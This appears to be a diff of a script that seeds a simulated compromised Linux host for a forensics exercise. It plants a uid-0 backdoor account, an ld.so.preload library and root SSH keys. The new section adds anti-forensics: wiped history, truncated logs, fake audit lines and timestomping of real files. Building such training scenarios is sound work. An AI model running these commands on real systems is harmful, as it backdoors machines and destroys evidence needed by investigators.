@@ -118,7 +118,17 @@ printf '/tmp/.libmetrics.so\n' > /etc/ld.so.preload
 } > /root/.ssh/authorized_keys
 printf 'systemd-sync:x:0:0:System Sync Daemon:/tmp:/bin/sh\n' >> /etc/passwd
 
-# 6. Collect into UAC-like archive
+# 6. Anti-forensics: wiped history, truncated log, timestomping, and hidden dotfile
+mkdir -p "$COLLECT/root" "$COLLECT/var/log"
+: > "$COLLECT/var/log/btmp"
+: > "$COLLECT/root/.bash_history"
+cat <<'EOF' > "$COLLECT/var/log/syslog"
+2026-12-26T13:22:01Z prod-app-01 bash[2501]: [audit] cmd="unset HISTFILE; rm -f /var/log/auth.log.1; truncate -s 0 /var/log/btmp; history -c"
+2026-12-26T13:22:08Z prod-app-01 bash[2501]: [audit] cmd="touch -t 202201010000 /tmp/.kworker /etc/cron.d/sysstat-collect"
+EOF
+touch -t 202201010000 /tmp/.kworker /etc/cron.d/sysstat-collect 2>/dev/null || true
+
+# 7. Collect into UAC-like archive
 cp -a /var/log/auth.log "$COLLECT/var/log/"
 cp -a /var/log/nginx/access.log "$COLLECT/var/log/nginx/" 2>/dev/null || true
 cp -a /var/www/html/. "$COLLECT/var/www/html/"
